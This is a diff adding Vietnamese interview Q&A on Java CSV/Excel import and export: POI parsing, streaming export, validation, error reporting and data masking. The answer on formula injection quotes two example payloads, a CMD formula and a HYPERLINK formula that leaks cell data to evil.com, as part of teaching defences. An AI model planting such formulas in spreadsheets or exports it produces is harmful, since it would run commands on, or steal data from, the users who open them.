+              case NUMERIC -> DateUtil.isCellDateFormatted(cell)
+                  ? cell.getLocalDateTimeCellValue().toLocalDate()
+                  : new BigDecimal(NumberToTextConverter.toText(cell.getNumericCellValue()));
+              case BOOLEAN -> cell.getBooleanCellValue();
+              default -> null;
+          };
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Bẫy mất số `0` đầu (Leading Zeros) và ký hiệu khoa học (`1.23E+11`):** Khi người dùng mở CSV/Excel gõ mã `001234` hoặc SĐT `090123456789`, Excel lưu thành `NUMERIC` `1234.0` hoặc `9.0123456789E10` -> gọi `String.valueOf(cell.getNumericCellValue())` sẽ ra `"1234.0"` sai bét! Cần hướng dẫn mẫu nhập dùng kiểu Text (`@`) và dùng `NumberToTextConverter.toText(...)`.
+          - Cần xử lý cả giá trị lỗi công thức Excel (`CellType.ERROR` như `#REF!`, `#DIV/0!`, `#N/A`) để báo lỗi ô cụ thể thay vì crash parser.
+        readmeRelated:
+          anchorList: []
+      - index: 9
+        question: "Bạn sẽ thiết kế xuất Excel khối lượng lớn để hạn chế bộ nhớ, đồng thời giữ được kiểu dữ liệu và cấu trúc cột ra sao?"
+        knowledge: "Cơ chế streaming khi xuất Excel lớn (như Apache POI `SXSSFWorkbook` giữ cửa sổ giới hạn dòng trong RAM và xả phần cũ ra đĩa tạm thay vì `XSSFWorkbook` giữ toàn bộ cây XML), kết hợp tái sử dụng `CellStyle` để tránh vượt giới hạn style và bảo toàn kiểu số/ngày."
+        answer: |
+          **Trả lời trực diện:**
+          Để xuất file Excel `.xlsx` hàng trăm nghìn dòng mà không tràn heap JVM, mình dùng cơ chế streaming **`SXSSFWorkbook`** (của Apache POI, hoặc thư viện nhẹ như **FastExcel**) với cửa sổ dòng giới hạn trong RAM (`rowAccessWindowSize = 200`), tái sử dụng một tập **`CellStyle` cố định** và ghi đúng kiểu số/ngày gốc thay vì biến mọi thứ thành chuỗi.
+
+          **Cơ chế & tối ưu thực tế khi xuất Excel lớn:**
+          - **Vì sao `XSSFWorkbook` chết ở file lớn?** `XSSFWorkbook` giữ toàn bộ cây XML của tất cả các ô trong RAM, chỉ 100,000 dòng × 20 cột đã có thể ngốn > 1–2 GB heap! `SXSSFWorkbook(200)` chỉ giữ 200 dòng gần nhất trong RAM, còn các dòng cũ tự động xả (flush) ra tệp XML tạm trên đĩa rồi đóng gói ZIP ở cuối.
+          - **Tái sử dụng `CellStyle` (tránh giới hạn 64,000 styles của Excel):** Tạo sẵn `headerStyle`, `currencyStyle`, `dateStyle` **một lần duy nhất** trước vòng lặp; tạo `CellStyle` mới bên trong vòng lặp cho mỗi dòng vừa tốn RAM vừa khiến Excel báo file bị hỏng khi mở!
+          - **Giữ đúng kiểu dữ liệu:** Cột số/tiền gọi `cell.setCellValue(amount.doubleValue())` (hoặc số nguyên) gắn `DataFormat`, cột ngày gọi `cell.setCellValue(localDate)` gắn format `yyyy-mm-dd` để người dùng Excel có thể `SUM`, lọc và sắp xếp trực tiếp.
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```java
+          try (SXSSFWorkbook wb = new SXSSFWorkbook(200)) { // Chỉ giữ tối đa 200 dòng trong RAM
+              wb.setCompressTempFiles(true); // Nén file tạm XML trên đĩa
+              CellStyle dateStyle = createDateStyle(wb); // Tạo style 1 lần ngoài vòng lặp
+              Sheet sheet = wb.createSheet("Export");
+              streamRowsFromDb(row -> writeRow(sheet, row, dateStyle));
+              wb.write(outputStream);
+              wb.dispose(); // BẮT BUỘC xóa file tạm trên đĩa sau khi ghi xong!
+          }
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Bẫy 1 — `autoSizeColumn()` trên `SXSSFWorkbook`:** Gọi `sheet.autoSizeColumn(col)` chỉ tính được trên 200 dòng đang nằm trong RAM (hoặc phải bật `trackAllColumnsForAutoSizing()` làm chậm rất nhiều); tốt nhất là đặt `setColumnWidth` cố định hợp lý!
+          - **Bẫy 2 — Quên `wb.dispose()`:** `SXSSFWorkbook` tạo file XML tạm trong `/tmp` (hàng trăm MB nếu không nén); quên gọi `wb.dispose()` (hoặc `dispose()` trong `finally` nếu lỗi giữa chừng) sẽ làm **đầy ổ đĩa server**!
+        readmeRelated:
+          anchorList: []
+      - index: 10
+        question: "Bạn sẽ phòng tránh việc dữ liệu do người dùng nhập trở thành công thức nguy hiểm khi xuất sang CSV hoặc Excel như thế nào?"
+        knowledge: "Lỗ hổng CSV/Formula Injection (CWE-1236): chuỗi nhập từ người dùng bắt đầu bằng `=`, `+`, `-`, `@`, tab hoặc CR có thể bị Excel thực thi thành công thức nguy hiểm; biện pháp vô hiệu hóa bằng tiền tố thoát (như dấu nháy đơn `'`) hoặc làm sạch khi xuất."
+        answer: |
+          **Trả lời trực diện:**
+          Lỗ hổng **CSV / Formula Injection (CWE-1236)** xảy ra khi nội dung chuỗi do người dùng nhập bắt đầu bằng các ký tự kích hoạt công thức như `=`, `+`, `-`, `@`, `\t` hoặc `\r` được xuất thẳng ra CSV/Excel và bị phần mềm bảng tính thực thi; biện pháp phòng ngừa chuẩn là **tiền tố hóa (prefix) bằng dấu nháy đơn `'`** hoặc chặn/vô hiệu hóa ở lớp xuất.
+
+          **Cơ chế tấn công & cách phòng thủ chuẩn:**
+          - **Nguy cơ thực tế:** Kẻ tấn công nhập tên hiển thị hoặc ghi chú đơn hàng là `=CMD|'/C calc'!A0` hoặc `=HYPERLINK("http://evil.com?leak="&A2, "Xem chi tiết")`. Khi nhân viên tài chính tải báo cáo CSV/Excel về mở bằng Microsoft Excel, công thức có thể chạy lệnh hoặc rò rỉ dữ liệu các ô khác qua URL!
+          - **Cách vô hiệu hóa khi xuất CSV:** Kiểm tra mọi ô kiểu chuỗi (sau khi cắt khoảng trắng đầu kiểm tra cả chuỗi gốc và chuỗi sau trim): nếu bắt đầu bằng `=`, `+`, `-`, `@`, `\t` (`0x09`), `\r` (`0x0D`), thêm dấu nháy đơn `'` ở đầu (VD `'=CMD...`) và bọc dấu nháy kép bình thường.
+          - **Cách vô hiệu hóa khi xuất Excel (`.xlsx`):** Trong Apache POI, luôn dùng `cell.setCellValue(str)` cho dữ liệu văn bản (POI tự đánh dấu kiểu string chứ không gọi `setCellFormula`), và vẫn nên thêm prefix `'` nếu người dùng mở sửa ô trên Excel.
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```java
+          public static String sanitizeCsvCell(String value) {
+              if (value == null || value.isEmpty()) return "";
+              char first = value.charAt(0);
+              if (first == '=' || first == '+' || first == '-' || first == '@' || first == '\t' || first == '\r') {
+                  return "'" + value; // Ngăn Excel/LibreOffice diễn giải thành công thức
+              }
+              return value;
+          }
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Bẫy với số âm hợp lệ (`-1500.50`):** Không áp dụng `sanitizeCsvCell` lên cột kiểu **số** thật (`BigDecimal`/`Long`) — nếu biến số âm `-1500` thành `'-1500`, người dùng sẽ không dùng hàm `SUM` được trên Excel! Chỉ áp dụng thoát công thức cho **các cột văn bản/tự do** (`String`), và với số âm thì đảm bảo đúng kiểu numeric.
+          - Lưu ý kiểm tra cả ký tự sau khoảng trắng đầu dòng (VD `" =1+1"` trên một số bảng tính vẫn có thể bị cắt khoảng trắng rồi chạy công thức).
+        readmeRelated:
+          anchorList: []
+      - index: 11
+        question: "Bạn sẽ xây dựng adapter cho một định dạng trao đổi chuyên dụng mà không làm phức tạp phần logic nghiệp vụ như thế nào?"
+        knowledge: "Mẫu thiết kế Ports and Adapters (Hexagonal Architecture) / Strategy: định nghĩa cổng đọc-ghi chuẩn hóa theo bản ghi domain để cô lập phần phân tích cú pháp của định dạng chuyên dụng (fixed-width, EDI, XML đặc thù) khỏi logic nghiệp vụ lõi."
+        answer: |
+          **Trả lời trực diện:**
+          Để hỗ trợ các định dạng chuyên dụng (như Fixed-Width ngân hàng, SWIFT/EDI, HL7 hay XML đặc thù) mà không làm rối logic nghiệp vụ, mình áp dụng kiến trúc **Ports & Adapters (Hexagonal) kết hợp Strategy**: lõi nghiệp vụ chỉ giao tiếp qua một cổng chung (`RecordReaderPort` / `RecordWriterPort`) trả về đối tượng trung gian sạch, còn toàn bộ chi tiết cú pháp được cô lập trong các Adapter riêng.
+
+          **Cấu trúc tách biệt cổng và bộ chuyển đổi:**
+          - **Port (Giao diện chung ở tầng Application):** Định nghĩa hợp đồng `Stream<ParsedRecord<T>> read(InputStream)` hoặc `Iterator` đóng gói được (`Closeable`), kèm thông tin ngữ cảnh vị trí (số dòng/độ lệch byte) để báo lỗi thống nhất.
+          - **Adapter theo từng định dạng:** `FixedWidthBankAdapter` (đọc theo offset độ dài cố định từng trường, xử lý padding khoảng trắng/số 0), `EdiOrderAdapter`, `CsvOrderAdapter`... đều cài đặt cùng Port và ánh xạ về một **Canonical Domain Input DTO** duy nhất.
+          - **Factory/Registry chọn Adapter:** Dựa vào cấu hình đối tác hoặc header/content-type để chọn Adapter phù hợp lúc runtime mà không chèn `if/else` định dạng vào code validation hay persistence.
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```java
+          public interface ImportSourcePort<T> extends AutoCloseable {
+              Iterator<ParsedRow<T>> iterator(); // Core chỉ nhận ParsedRow(location, dto, syntaxErrors)
+          }
+          // Core pipeline hoàn toàn không biết nguồn là Fixed-Width, EDI hay CSV:
+          try (ImportSourcePort<PaymentDto> source = adapterFactory.open(partnerConfig, inputStream)) {
+              importCoreService.process(source);
+          }
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Bẫy rò rỉ khái niệm định dạng vào Domain:** Đừng để `CSVRecord`, `Row` (POI) hay `JsonNode` lọt vào tham số của `Validator` hay `Service` nghiệp vụ — nếu làm vậy, mỗi lần thêm một định dạng chuyên dụng mới bạn lại phải sửa code lõi!
+          - Với định dạng Fixed-Width (cắt theo vị trí byte/ký tự), cần quy định rõ cắt theo **ký tự Unicode** hay **byte** vì chữ tiếng Việt có dấu có số byte UTF-8 lớn hơn số ký tự.
+        readmeRelated:
+          anchorList: []
+  - groupID: 4
+    groupName: Ánh xạ, chuẩn hóa, validation và báo cáo lỗi bản ghi
+    questions:
+      - index: 0
+        question: "Bạn sẽ thiết kế ánh xạ từ bản ghi nhập thành DTO và thực thể nghiệp vụ để kiểm soát trường nào được phép cập nhật ra sao?"
+        knowledge: "Mẫu DTO đầu vào tách biệt hoàn toàn với Entity lưu trữ (tránh lỗ hổng Mass Assignment), định nghĩa rõ whitelist các trường được phép tạo/cập nhật và tầng ánh xạ tường minh để kiểm soát chuyển đổi trạng thái."
+        answer: |
+          **Trả lời trực diện:**
+          Không bao giờ bind trực tiếp tệp nhập vào JPA/Domain Entity vì dễ dính lỗ hổng **Mass Assignment** (sửa nhầm `id`, `tenantId`, `role`, `approvedBy`); mình luôn dùng **Input DTO riêng có danh sách trường whitelist** và tầng ánh xạ tường minh để kiểm soát chính xác trường nào được phép gán khi tạo mới hoặc cập nhật.
+
+          **Cơ chế kiểm soát ánh xạ an toàn:**
+          - **Tách DTO theo ngữ cảnh ghi:** `CreateProductImportDto` cho phép gán `sku`, `name`, `price`; trong khi `UpdatePriceImportDto` chỉ chứa `sku` và `price` (ngăn người dùng nhập đè `status` hay `createdBy`).
+          - **Kiểm soát chuyển đổi trạng thái:** Các trường nhạy cảm (như `status` hoặc `balance`) không cho phép gán thẳng qua setter mà phải đi qua phương thức nghiệp vụ của Entity để kiểm tra điều kiện hợp lệ (State Machine).
+          - **Tách rõ trường kỹ thuật nội bộ:** `id`, `tenantId`, `createdAt`, `version` luôn lấy từ hệ thống/ngữ cảnh xác thực, không lấy từ tệp nhập.
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```java
+          public record ProductUpsertDto(String sku, String name, BigDecimal price) {} // Chỉ chứa 3 trường whitelist
+
+          public void applyUpdate(ProductEntity entity, ProductUpsertDto dto) {
+              entity.rename(dto.name());     // Không đụng vào entity.id, entity.tenantId hay entity.auditStatus
+              entity.changePrice(dto.price());
+          }
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Bẫy MapStruct / BeanUtils.copyProperties():** Nếu dùng `BeanUtils.copyProperties(source, target)` một cách máy móc mà DTO có lỡ chứa trường nhạy cảm (hoặc dùng `Map`), có thể ghi đè nhầm cột nội bộ — hãy cấu hình MapStruct `@Mapping(target = "tenantId", ignore = true)` và test đơn vị cho mapper.
+          - Phân biệt trường hợp `null` trong DTO khi update: chỉ cập nhật khi hợp đồng quy định cho phép ghi đè.
+        readmeRelated:
+          anchorList: []
+      - index: 1
+        question: "Bạn sẽ xác định các bước chuẩn hóa dữ liệu và giới hạn việc chuẩn hóa để tránh thay đổi ý nghĩa dữ liệu gốc như thế nào?"
+        knowledge: "Các phép chuẩn hóa an toàn (trim khoảng trắng đầu/cuối, chuẩn hóa Unicode NFC/NFKC, chuẩn hóa chữ hoa/thường cho mã code) so với giới hạn không được tự ý sửa dữ liệu làm biến dạng ý nghĩa nghiệp vụ (như bỏ số 0 đầu mã bưu chính hay làm tròn tiền tệ)."
+        answer: |
+          **Trả lời trực diện:**
+          Chuẩn hóa dữ liệu trước khi validate giúp giảm lỗi vặt (như khoảng trắng thừa hoặc khác dạng tổ hợp Unicode), nhưng chỉ được áp dụng các **phép biến đổi bảo toàn ý nghĩa (lossless normalization)**; tuyệt đối không tự ý sửa dữ liệu làm thay đổi ngữ nghĩa gốc như bỏ số `0` đầu mã, làm tròn số tiền hoặc tự đoán lại ngày sai định dạng.
+
+          **Ranh giới giữa chuẩn hóa an toàn và biến dạng dữ liệu:**
+          - **Được phép chuẩn hóa (An toàn):**
+            - Cắt khoảng trắng đầu/cuối (`trim` / `strip()` hỗ trợ Unicode whitespace) cho mã, email, tên.
+            - Chuẩn hóa Unicode về **NFC** (`Normalizer.normalize(s, Form.NFC)`) để tránh cùng một tên tiếng Việt từ macOS (NFD) và Windows (NFC) không khớp nhau khi so sánh/tra cứu.
+            - Đưa mã định danh/email về chữ thường/hoa chuẩn (`Locale.ROOT`) nếu hợp đồng quy định case-insensitive.
+          - **Cấm tự ý sửa (Gây hỏng dữ liệu):**
+            - Không ép kiểu số cho mã bưu chính, SĐT, số tài khoản (sẽ mất số `0` đầu).
+            - Không tự ý làm tròn số tiền (`12.345 -> 12.35`) hay tự đổi dấu `,` thành `.` khi không chắc locale — phải báo lỗi để người gửi sửa đúng hợp đồng.
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```java
+          public static String normalizeCode(String raw) {
+              if (raw == null) return null;
+              String nfc = Normalizer.normalize(raw.strip(), Normalizer.Form.NFC);
+              return nfc.isEmpty() ? null : nfc.toUpperCase(Locale.ROOT);
+          }
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Bẫy với tên/mật khẩu/chuỗi văn bản tự do:** Không `toUpperCase()`/`toLowerCase()` tên riêng hoặc mật khẩu; và luôn truyền `Locale.ROOT` khi chuyển hoa/thường mã code để tránh lỗi ngôn ngữ (như chữ `'i'` ở locale Thổ Nhĩ Kỳ).
+          - Khi chuẩn hóa xóa bỏ chuỗi chỉ gồm khoảng trắng thành `null`, hãy lưu lại giá trị gốc chưa chuẩn hóa (nếu cần) để trích dẫn chính xác trong báo cáo lỗi.
+        readmeRelated:
+          anchorList: []
+      - index: 2
+        question: "Bạn sẽ phân biệt lỗi cú pháp tệp, lỗi schema và lỗi nghiệp vụ ở từng bản ghi trong báo cáo nhập như thế nào?"
+        knowledge: "Phân tầng lỗi trong pipeline nhập: lỗi cú pháp/vật lý tệp (sai encoding, hỏng cấu trúc CSV/JSON khiến không đọc được bản ghi), lỗi schema/kiểu dữ liệu từng trường (thiếu trường, sai định dạng) và lỗi nghiệp vụ (trạng thái không hợp lệ, vi phạm ràng buộc miền)."
+        answer: |
+          **Trả lời trực diện:**
+          Trong báo cáo kết quả import, mình phân tách rõ lỗi theo **3 tầng pipeline** (`SYNTAX / FILE_FORMAT`, `SCHEMA / DATA_TYPE`, và `BUSINESS_RULE`) với mã lỗi chuẩn hóa riêng, giúp cả hệ thống quyết định dừng hay tiếp tục và giúp người dùng biết chính xác cần sửa cấu trúc tệp hay sửa dữ liệu nghiệp vụ.
+
+          **Bảng phân tầng lỗi trong báo cáo nhập:**
+
+          | Tầng lỗi | Bản chất & Ví dụ | Phạm vi & Cách xử lý |
+          |---|---|---|
+          | **1. Lỗi Cú pháp / Vật lý tệp** (`SYNTAX_ERROR`) | Sai encoding UTF-8, hỏng cấu trúc JSON/XML, dấu nháy CSV chưa đóng, thiếu cột header. | Thường ảnh hưởng cả tệp hoặc không xác định được ranh giới dòng -> **fail-fast** dừng nhập ngay. |
+          | **2. Lỗi Schema / Kiểu dữ liệu** (`SCHEMA_ERROR`) | Thiếu trường bắt buộc, `"abc"` ở cột số, sai định dạng ngày `2026-13-45`, vượt độ dài tối đa. | Thuộc từng bản ghi -> ghi nhận tọa độ trường/cột và bỏ qua bản ghi đó (hoặc dừng nếu vượt ngưỡng). |
+          | **3. Lỗi Nghiệp vụ / Trạng thái** (`BUSINESS_ERROR`) | `endDate < startDate`, mã `sku` không tồn tại trong DB, không đủ hạn mức, đơn đã hủy không cho sửa. | Phát hiện ở tầng Validator (stateless/stateful) -> gắn mã lỗi nghiệp vụ rõ ràng theo bản ghi. |
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```java
+          public enum ErrorStage { SYNTAX, SCHEMA, BUSINESS }
+          public record ImportError(long rowNumber, String fieldPath, ErrorStage stage, String code, String message) {}
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Bẫy trộn lẫn mã lỗi:** Đừng để một trường hợp sai định dạng ngày (`"31/02/2026"`) và lỗi không tìm thấy sản phẩm trong DB đều trả cùng một câu chung `"Invalid data"` — người dùng kỹ thuật cần sửa schema khác với nhân viên nghiệp vụ cần kiểm tra mã hàng.
+          - Nếu một dòng đã dính lỗi `SCHEMA` (không parse được `quantity` thành số), hãy **bỏ qua** bước `BUSINESS` kiểm tra `quantity <= stock` trên trường đó để không sinh thêm lỗi dây chuyền vô nghĩa.
+        readmeRelated:
+          anchorList: []
+      - index: 3
+        question: "Bạn sẽ xây dựng validation liên trường và validation dựa trên dữ liệu đã tồn tại như thế nào?"
+        knowledge: "Kỹ thuật validation hai cấp: cross-field validation trên phạm vi một bản ghi (như `startDate <= endDate`, tổng tỷ lệ = 100%) và stateful validation đối chiếu DB/cache (kiểm tra tồn tại khóa ngoại, duy nhất) được tối ưu bằng truy vấn lô thay vì N+1 query."
+        answer: |
+          **Trả lời trực diện:**
+          Mình chia validation nghiệp vụ làm hai bước tuần tự: **Stateless Cross-Field Validation** (kiểm tra ràng buộc nhiều trường ngay trong từng DTO) chạy trước trong RAM, sau đó mới gom theo từng lô (chunk 500 bản ghi) để chạy **Stateful Validation theo lô** đối chiếu với DB (khóa ngoại, trùng lặp) nhằm triệt tiêu lỗi hiệu năng `N+1 query`.
+
+          **Chi tiết cài đặt từng cấp validation:**
+          - **Cấp 1 — Cross-Field Validation (trong bộ nhớ):** Kiểm tra quan hệ giữa các trường của cùng bản ghi (VD `startDate <= endDate`, `discountPrice <= listPrice`, tổng tỷ lệ các dòng chia `== 100%`, hoặc nếu `paymentMethod == BANK` thì `bankCode` bắt buộc). Thực hiện bằng custom ConstraintValidator hoặc hàm domain rõ ràng.
+          - **Cấp 2 — Stateful Validation theo lô (Batch Lookup):** Nếu một tệp có 50,000 dòng cần kiểm tra `categoryCode` và `sku` có tồn tại trong DB hay không, tuyệt đối không gọi `repo.existsBySku(sku)` 50,000 lần! Thay vào đó, gom tập `Set<String> skus` của cả lô 500 dòng, chạy **1 câu truy vấn `SELECT sku FROM products WHERE sku = ANY(?)`** (hoặc dùng cache cục bộ cho bảng danh mục nhỏ) để đối chiếu cho toàn bộ lô.
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```java
+          // Tối ưu Stateful Validation cho cả lô 500 dòng bằng 1 câu truy vấn thay vì 500 lần query DB
+          Set<String> batchSkus = chunk.stream().map(OrderRow::sku).collect(Collectors.toSet());
+          Set<String> existingSkus = productDao.findExistingSkus(batchSkus); // 1 round-trip cho cả chunk
+          for (OrderRow row : chunk) {
+              if (!existingSkus.contains(row.sku())) errors.add(error(row, "sku", "SKU_NOT_FOUND"));
+          }
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Bẫy race condition sau khi validate:** Kiểm tra `exists` ở bước validate chỉ là kiểm tra trước để tạo báo cáo lỗi đẹp; trong môi trường đồng thời, vẫn phải giữ **`UNIQUE` / `FOREIGN KEY` constraint ở DB** làm chốt chặn cuối cùng và xử lý `SQLException 23xxx` nếu có luồng khác vừa sửa dữ liệu giữa lúc kiểm tra và lúc ghi.
+          - Chỉ chạy Stateful DB lookup cho những bản ghi **đã vượt qua** Schema + Cross-Field validation để giảm tải vô ích lên DB.
+        readmeRelated:
+          anchorList: []
+      - index: 4
+        question: "Bạn sẽ ghi nhận số dòng, tên cột, đường dẫn trường và giá trị có vấn đề để người dùng sửa tệp dễ dàng ra sao?"
+        knowledge: "Cấu trúc bản ghi lỗi thân thiện cho người sửa tệp: tọa độ định vị chính xác (số dòng vật lý, tên sheet/cột hoặc đường dẫn trường), mã lỗi chuẩn hóa, thông điệp rõ nguyên nhân và giá trị đầu vào bị từ chối (đã kiểm soát an toàn)."
+        answer: |
+          **Trả lời trực diện:**
+          Một thông báo lỗi nhập liệu hữu ích phải trả lời đủ 4 thông tin cho người sửa tệp: **định vị chính xác ở đâu** (sheet, số dòng vật lý, tên cột hoặc JSON path), **giá trị nào bị từ chối** (đã cắt ngắn/che nếu nhạy cảm), **mã lỗi & lý do sai**, và **gợi ý định dạng hợp lệ**.
+
+          **Chuẩn hóa cấu trúc bản ghi lỗi theo từng định dạng:**
+          - **Với CSV:** Ghi rõ `recordNumber` (thứ tự bản ghi), `physicalLine` (số dòng thực khi mở trình soạn thảo, rất quan trọng nếu các dòng trước có xuống dòng trong ô!) và `columnName` (kèm chỉ số cột nếu cần).
+          - **Với Excel:** Ghi rõ `sheetName`, `rowNumber` (đánh số từ **1** giống Excel thay vì 0-based của POI!), và `cellRef` (ví dụ `"Orders!D15"`).
+          - **Với JSON / XML:** Ghi rõ `recordIndex` và đường dẫn cụ thể (`items[2].unitPrice` hoặc XPath `/Orders/Order[3]/Amount`).
+          - **Kèm dữ liệu tham chiếu an toàn:** Đính kèm `rejectedValue` (cắt tối đa 100 ký tự và che thông tin nhạy cảm) để người dùng đối chiếu ngay mà không phải mở đoán.
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```json
+          {
+            "location": "Orders!D15",
+            "rowNumber": 15,
+            "field": "unitPrice",
+            "rejectedValue": "-500",
+            "errorCode": "MIN_VALUE_VIOLATION",
+            "message": "Giá đơn vị phải >= 0"
+          }
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Bẫy 0-based vs 1-based indexing:** Apache POI đánh số dòng/cột từ `0`, nhưng người dùng mở Excel thấy dòng `1` là tiêu đề và dòng `15` là dữ liệu! Nếu báo lỗi theo `0-based` (`row 14`), người dùng sẽ sửa nhầm sang dòng khác!
+          - Khi xuất danh sách lỗi ra chính tệp CSV/Excel cho người dùng tải về sửa và **nhập lại**, giữ nguyên các cột gốc của dòng lỗi kèm 2 cột cuối là `error_columns` và `error_reason` (cũng nhớ thoát công thức CSV Injection cho các ô!).
+        readmeRelated:
+          anchorList: []
+      - index: 5
+        question: "Bạn sẽ quyết định khi nào dừng toàn bộ quá trình nhập và khi nào tiếp tục bỏ qua bản ghi lỗi theo những tiêu chí nào?"
+        knowledge: "Hai chiến lược xử lý lỗi khi nhập lô: fail-fast / all-or-nothing (dừng ngay hoặc rollback toàn bộ khi sai cấu trúc tệp hay vượt ngưỡng tỷ lệ lỗi cho phép) so với partial success / skip-and-report (bỏ qua bản ghi lỗi để lưu bản ghi hợp lệ kèm tệp báo cáo lỗi)."
+        answer: |
+          **Trả lời trực diện:**
+          Quyết định **Fail-Fast (All-or-Nothing)** hay **Partial Success (Skip-and-Report)** phụ thuộc vào **tính toàn vẹn nghiệp vụ của lô dữ liệu**, **loại lỗi phát sinh** (lỗi cấu trúc file vs lỗi dữ liệu từng dòng) và **ngưỡng tỷ lệ lỗi cho phép**.
+
+          **Bảng tiêu chí lựa chọn chiến lược xử lý lỗi:**
+
+          | Tiêu chí | Chọn Fail-Fast / Rollback toàn bộ | Chọn Skip-and-Report (Partial Success) |
+          |---|---|---|
+          | **Tính toàn vẹn lô** | Các dòng phụ thuộc nhau chặt (VD bảng cân đối kế toán tổng Nợ = tổng Có, 1 hóa đơn nhiều dòng). | Các bản ghi độc lập tương đối (danh mục sản phẩm, danh sách khách hàng). |
+          | **Loại lỗi** | Sai encoding, thiếu cột header, dấu nháy chưa đóng, nhầm loại tệp. | Một số dòng thiếu trường tùy chọn, sai định dạng ngày hoặc trùng khóa. |
+          | **Ngưỡng lỗi (`errorThreshold`)** | Tỷ lệ lỗi vượt ngưỡng (VD `> 10%` tổng dòng -> dấu hiệu gửi nhầm file!). | Dưới ngưỡng cho phép -> lưu phần đúng, xuất báo cáo lỗi để sửa phần sai. |
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```java
+          // Pha 1: Validate trước (hoặc trong staging) -> kiểm tra lỗi cấu trúc và ngưỡng tỷ lệ lỗi
+          if (headerMissing || fileCorrupted) return ImportOutcome.ABORTED_SYNTAX;
+          double errorRate = (double) errorCount / Math.max(1, totalRows);
+          if (errorRate > policy.maxErrorRate()) {
+              return ImportOutcome.ABORTED_THRESHOLD_EXCEEDED; // Không commit bản ghi nào nếu > 10% lỗi
+          }
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Mẹo thực tế rất hay — Dry-Run / Two-Phase Validate-Then-Commit:** Với tệp tài chính hoặc bảng giá quan trọng, có thể chạy pha **Validate toàn bộ tệp trước** (hoặc nạp vào bảng staging) rồi chỉ cho phép ghi vào bảng chính nếu `0` lỗi hoặc sau khi người dùng xem preview và bấm "Xác nhận nhập các dòng hợp lệ".
+          - Trong chế độ `Skip-and-Report`, nhớ cảnh báo rõ người dùng **không được nhập lại cả tệp cũ** (nếu chế độ là `APPEND`) mà chỉ tải về tệp các dòng lỗi đã sửa để nhập bổ sung.
+        readmeRelated:
+          anchorList: []
+      - index: 6
+        question: "Bạn sẽ thiết kế báo cáo kết quả nhập có tổng số bản ghi, số thành công và danh sách lỗi mà vẫn bảo vệ dữ liệu nhạy cảm ra sao?"
+        knowledge: "Thiết kế tóm tắt kết quả nhập (tổng dòng đọc, thành công, bỏ qua/trùng, lỗi, đường dẫn tải báo cáo lỗi chi tiết) kết hợp nguyên tắc che/ẩn dữ liệu nhạy cảm (masking PII/token) trong thông báo giá trị bị từ chối."
+        answer: |
+          **Trả lời trực diện:**
+          Báo cáo kết quả import nên tách thành **hai phần**: một **bản tóm tắt định lượng** (`totalRead`, `insertedCount`, `updatedCount`, `skippedDuplicateCount`, `failedCount`, `errorReportDownloadUrl`) và một **tệp/danh sách lỗi chi tiết giới hạn kích thước**, đồng thời áp dụng **masking/redaction** cho mọi trường nhạy cảm (CCCD, số thẻ, mật khẩu, token) trước khi lưu hay hiển thị.
+
+          **Nguyên tắc thiết kế báo cáo an toàn & dễ hành động:**
+          - **Đảm bảo cân bằng số đếm (Accounting Check):** `totalRead == inserted + updated + skipped + failed` — giúp người dùng và kiểm toán đối chiếu được không có bản ghi nào "biến mất" âm thầm.
+          - **Không nhồi 50,000 lỗi vào một JSON response HTTP:** Trả về top `50–100` lỗi đầu tiên trong API response để hiển thị nhanh trên UI, còn toàn bộ danh sách lỗi ghi theo luồng ra tệp CSV/NDJSON lưu trên Object Storage với link tải xuống có chữ ký ngắn hạn (presigned URL).
+          - **Bảo vệ dữ liệu nhạy cảm (PII/PCI):** Đánh dấu các cột nhạy cảm trong metadata schema (`sensitive = true`). Khi ghi `rejectedValue` vào báo cáo lỗi hoặc log, che bớt giá trị (ví dụ `090****678`, `****-****-****-1234`, hoặc thay bằng `"[REDACTED]"`).
+
+          **Ví dụ minh họa ngắn gọn:**
+          ```java
+          public static String safeRejectedValue(FieldSchema field, String raw) {
+              if (raw == null) return null;
+              if (field.isSensitive()) return maskSensitive(raw); // VD "0901234567" -> "090****567"
+              return raw.length() > 80 ? raw.substring(0, 80) + "..." : raw;
+          }
+          ```
+
+          **Lưu ý thực tế / Bẫy phỏng vấn:**
+          - **Bẫy bảo mật tải báo cáo lỗi:** Tệp báo cáo lỗi thường chứa dữ liệu người dùng vừa tải lên (có thể gồm email, SĐT, địa chỉ) -> bắt buộc kiểm tra **quyền sở hữu (ownership/tenant)** khi tải link `errorReportDownloadUrl` và đặt chính sách tự xóa tệp sau `N` ngày (retention policy).
+          - Không dùng thông báo lỗi thô của JDBC/DB (`SQLException.getMessage()`) đưa thẳng ra báo cáo vì có thể làm lộ tên bảng, cấu trúc nội bộ hoặc giá trị khóa của tenant khác.
+        readmeRelated:
+          anchorList: []
+      - index: 7
+        question: "Bạn sẽ xử lý bản ghi trùng khóa hoặc trùng nội dung trong một tệp và giữa nhiều lần nhập như thế nào?"
+        knowledge: "Phân loại trùng lặp nội tệp (duplicate key/row trong cùng một file — phát hiện qua tập khóa đã thấy hoặc truy vấn staging) và trùng lặp liên lần nhập (dùng natural key/business key để quyết định bỏ qua, cập nhật upsert hay báo xung đột)."
+        answer: |
+          **Trả lời trực diện:**
